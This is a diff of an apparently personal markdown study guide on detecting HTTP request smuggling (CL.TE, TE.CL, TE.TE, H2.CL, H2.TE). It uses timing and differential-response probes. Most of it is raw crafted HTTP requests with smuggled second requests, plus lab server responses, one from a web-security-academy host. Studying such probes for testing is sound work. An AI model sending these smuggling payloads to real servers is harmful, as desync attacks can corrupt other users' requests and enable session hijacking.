@@ -2,13 +2,13 @@
 
 Here we will learn how to Identify HTTP Desync using various tehchniques. If the front-end and back-end are vulnerable to HTTP Desync, we can potentially achieve HTTP Request Smuggling.
 
-<h1>Timing Techniques</h1>
+<h2>CL.TE Identification</h2>
 
-<h2>CL.TE Identification Via Timing Technique</h2>
+The front end uses content length to frame the boundary of a request, while the backend uses chunked data.
 
-If the front end prefers content-length and the backend prefers transfer-encoding: chunked, then the following request will cause a visible timing delay or server timeout.
+**CL.TE - Cause A Time Delay/Server Timeout**
 
-[CL.TE Identification Timing Technique REQUEST]
+[REQUEST]
 
 ```
 POST / HTTP/1.1
@@ -32,17 +32,54 @@ Content-Length: 125
 <html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
 ```
 
-In the above request, the front-end (reverse-proxy) prefers the content-length and says 'okay, this request has 6 bytes...so the request ends at the "c"'...and then forwards the request to the back-end without the ending 'X'
-character. The back-end (prefering transfer-encoding: chunked) receives the request and says 'okay, time to start reading chunks...the first chunk has 3 bytes...I see the bytes "abc\r\n" but that's only 5 bytes and there is no
-0\r\n\r\n terminator or any other chunk sizes...so I'll wait until I get more data, or the 0\r\n\r\n to terminate the chunk'. 
 
-The back-end then waits for a terminator, or another chunk size until the server times out the request. This identifies a CL.TE HTTP Desync scenario
+**CL.TE - Cause A Differential Response**
 
-<h2>TE.CL Identification Via Timing Technique</h2>
+[REQUEST - SEND TWICE]
 
-If the front-end prefers transfer-encoding: chunked and the backend prefers content-length, then the following request will cause a visible timing delay or server timeout
+```
+POST / HTTP/1.1
+Host: vulnerable-website.com
+Transfer-Encoding: chunked
+Content-Length: 55
 
-[TE.CL Identification Timing Technique REQUEST]
+0
+
+GET /fakepath6942031337.txt HTTP/1.1
+X-Ignored: X
+```
+
+[RESPONSE 1 - TRUNCATED]
+
+```
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=B7zhxbKMKvFOgLv9rrmQlSJqsTgyx9M3; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 8147
+```
+
+[RESPONSE 2]
+
+```
+HTTP/1.1 404 Not Found
+Content-Type: application/json; charset=utf-8
+Set-Cookie: session=eqwApntsg3Sf876u59aaqVyjiCQJG0eu; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 11
+
+"Not Found"
+```
+
+<h2>TE.CL Identification</h2>
+
+The front-end uses chunked data to frame the boundaries of the request, while the back-end uses content-length.
+
+**TE.CL - Cause A Time Delay/Server Timeout**
+
+[REQUEST]
 
 ```
 POST / HTTP/1.1
@@ -66,71 +103,46 @@ Content-Length: 125
 <html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
 ```
 
+**TE.CL - Cause A Differential Response**
 
-Since the front-end server uses the Transfer-Encoding header, it will forward only part of this request, omitting the X. The back-end server uses the Content-Length header, expects more content in the message body,
-and waits for the remaining content to arrive. This will cause an observable time delay.
-
-
-<h1>Differential Responses</h1>
-
-<h2>CL.TE Identification Via Differential Responses</h2>
-
-1. Identify the baseline response for a request:
-
-[Base Line Request]
+[REQUEST - SEND TWICE]
 
 ```
 POST / HTTP/1.1
-Host: vulnerable-website.com
+Host: 0a2a00eb03bb5c49816e612d0018006c.web-security-academy.net
 Content-Type: application/x-www-form-urlencoded
-Content-Length: 14
+Content-Length: 4
+Transfer-Encoding: chunked
 
-query=smuggled
+9e
+GET /404 HTTP/1.1
+Host: 0a2a00eb03bb5c49816e612d0018006c.web-security-academy.net
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 144
+
+x=
+0
+
+
 ```
 
-[RESPONSE]
+[RESPONSE 1 - TRUNCATED]
 
 ```
 HTTP/1.1 200 OK
-
-...
+Content-Type: text/html; charset=utf-8
+Set-Cookie: session=QoAtWz1wWRanKVZAIeauOHgdnz8vbpTu; Secure; HttpOnly; SameSite=None
+X-Frame-Options: SAMEORIGIN
+Connection: close
+Content-Length: 7994
 ```
 
-2. Send the following request
-
-[Poisioning the next request]
-
-```
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Transfer-Encoding: chunked
-Content-Length: 55
-
-0
-
-GET /fakepath6942031337.txt HTTP/1.1
-X-Ignored: X
-```
-
-3. Resend the baseline request from step 1 and you should get a 404 error this time because the URL path is poisioned with a nonexistant path from the smuggled data
-
-[Resending the Baseline Request]
-
-```
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 14
-
-query=smuggled
-```
-
-[Response]
+[RESPONSE 2]
 
 ```
 HTTP/1.1 404 Not Found
 Content-Type: application/json; charset=utf-8
-Set-Cookie: session=IaejSil9GXN3Yd8wEwRfZLV8tFejPt2X; Secure; HttpOnly; SameSite=None
+Set-Cookie: session=pzGOxiBX4uracP5varEGhHo23jgKTTG6; Secure; HttpOnly; SameSite=None
 X-Frame-Options: SAMEORIGIN
 Connection: close
 Content-Length: 11
@@ -138,78 +150,9 @@ Content-Length: 11
 "Not Found"
 ```
 
-If the attack is successful, then the last two lines of this request are treated by the back-end server as belonging to the next request that is received. This creates a GET request to a nonexistant path. The ending request looks like this:
-
-```
-GET /fakepath6942031337.txt HTTP/1.1
-X-Ignored: XPOST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 14
-
-query=smuggled
-```
-
-<h2>TE.CL Identification Via Differential Responses</h2>
-
-To confirm a TE.CL HTTP Desync vulnerability via differential responses, follow these steps:
-
-1. Identify a baseline response from the server to a request
-
-```
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 14
-
-query=smuggled
-```
-
-2. Send the following request
-
-```
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 4
-Transfer-Encoding: chunked
-
-7b
-GET /404 HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 144
-
-x=
-0
-
-
-```
-
-3.  If the attack is successful, then everything from GET /404 onwards is treated by the back-end server as belonging to the next request that is received. This will cause the subsequent "normal" request to look like this:
-
-```
-GET /404 HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 144
-
-x=
-0
-
-POST / HTTP/1.1
-Host: vulnerable-website.com
-Content-Type: application/x-www-form-urlencoded
-Content-Length: 14
-
-query=smuggled
-```
-
-Since this request now contains an invalid URL, the server will respond with status code 404, indicating that the attack request did indeed interfere with it.
-
 <h2>TE.TE Identification</h2>
 
-**Timing Delay/Server Timeout**
+**TE.TE - Cause A Time Delay/Server Timeout**
 
 ```
 POST / HTTP/1.1
@@ -233,7 +176,7 @@ Content-Length: 125
 <html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
 ```
 
-**CAUSE A DIFFERENTIAL RESPONSE**
+**TE.TE - Cause A Differential Response**
 
 [REQUEST]
 
@@ -282,11 +225,11 @@ Content-Length: 11
 
 <h1>How To Identify HTTP/2 Desync Vulnerabilities - FOR EDUCATIONAL PURPOSES ONLY</h1>
 
-<h2>H2.CL</h2>
+<h2>H2.CL Identification</h2>
 
-**Cause A Differential Response**
+**H2.CL - Cause A Differential Response**
 
-[REQUEST]
+[REQUEST - SEND TWICE]
 
 ```
 POST / HTTP/2
@@ -323,9 +266,9 @@ Content-Length: 11
 "Not Found"
 ```
 
-<h2>H2.TE</h2>
+<h2>H2.TE Identification</h2>
 
-**Cause A Time Delay/Server Timeout**
+**H2.TE - Cause A Time Delay/Server Timeout**
 
 [REQUEST]
 
@@ -348,9 +291,9 @@ Content-Length: 125
 <html><head><title>Server Error: Proxy error</title></head><body><h1>Server Error: Communication timed out</h1></body></html>
 ```
 
-**Cause A Differential Response**
+**H2.TE - Cause A Differential Response**
 
-[ATTACK]
+[REQUEST - SEND TWICE]
 
 ```
 POST / HTTP/2
